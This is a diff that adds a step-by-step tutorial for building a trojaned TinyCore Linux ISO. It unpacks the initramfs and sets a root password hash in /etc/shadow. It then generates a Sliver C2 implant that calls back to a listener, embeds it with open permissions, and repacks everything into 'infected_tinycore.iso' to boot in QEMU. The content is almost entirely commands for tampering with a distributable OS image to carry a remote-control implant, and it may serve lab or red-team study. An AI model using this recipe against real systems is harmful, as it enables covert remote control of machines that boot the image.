@@ -1,1 +1,58 @@
-a
+## Step 1 - Prepare
+**Download Tinycore Core** - http://www.tinycorelinux.net/downloads.html  
+  
+**Download Qemu** - https://qemu.weilnetz.de/w64/2025/
+  
+**Kali VM** with makeisofs. Run the command below to get the makeisofs command:  
+`sudo apt install genisoimage`  
+  
+If you face issues with apt install with Kali, refer to the links below:  
+1. https://benleeyr.wordpress.com/2025/08/11/kali-error-missing-key-827/
+2. https://benleeyr.wordpress.com/2023/12/12/kali-unable-to-locate-package/
+
+## Step 2 - Unpack
+1. In Windows, unzip Core-current.iso > navigate into boot folder
+2. Copy core.gz into Kali Desktop
+3. Launch Terminal in Kali and run the commands below  
+ `cd Desktop`  
+ `mkdir corefs`  
+ `cd corefs`  
+ `gzip -dc ../core.gz | sudo cpio -idm --no-absolute-filenames`
+
+This unpacks the VM OS files into ~/Desktop/corefs
+
+## Step 3 - Modify
+1. You may choose to modify /etc/shadow to input a password for root, as TinyCore doesn't have a password for root  
+ `cd ~/Desktop/corefs/etc`  
+ `sudo nano shadow`  
+ Input `root:$1$df1h96V7$YerCPpgXn6D1SK/vgZAtn1:20307:0:99999:7:::` for default root password as of root
+
+2. Generate a Sliver C2 payload and embed into TinyCore's /root folder  
+ `sudo systemctl sliver start`  
+ `sliver`  
+ `generate --os linux --arch 386 --format elf --http <listener IP or URL> --save output.elf`
+ `exit`  
+ `sudo cp output.elf ~/Desktop/corefs/root`  
+ `sudo chmod 777 ~/Desktop/corefs/root/output.elf`
+
+## Step 4 - Repack
+1. Repack with commands below to create an infected core.gz on ~/Desktop:  
+ `cd ~/Desktop/corefs`  
+ `find . -print | sudo cpio -o -H newc -R root:root > ../core.cpio`  
+ `gzip ../core.cpio`  
+ `mv ../core.cpio.gz ../core.gz`  
+
+2. Create a temporary folder to hold new content + old bootloaders:  
+ `cd ~/Desktop`  
+ `mkdir tempo`  
+
+3. Unzip Core-current.iso in Windows, copy both boot and [BOOT] folders into Kali ~/Desktop/tempo, then run the commands to replace the clean core.gz, with infected core.gz, then package into ISO:  
+ `cd ~/Desktop/tempo/boot`  
+ `rm -f core.gz`  
+ `cp ~/Desktop/core.gz ~/Desktop/tempo/boot`  
+ `cd ~/Desktop`  
+ `mkisofs -o infected_tinycore.iso -R -J -V "TINYCORE" -no-emul-boot -boot-load-size 4 -boot-info-table -b boot/isolinux/isolinux.bin -c boot/isolinux/boot.cat ~/Desktop/tempo`  
+
+## Step 5 - Run
+Copy out infected_tinycore.iso to Windows, then run with qemu  
+`qemu-system-x86_64.exe -boot d -cdrom infected_tinycore.iso -m 1024`
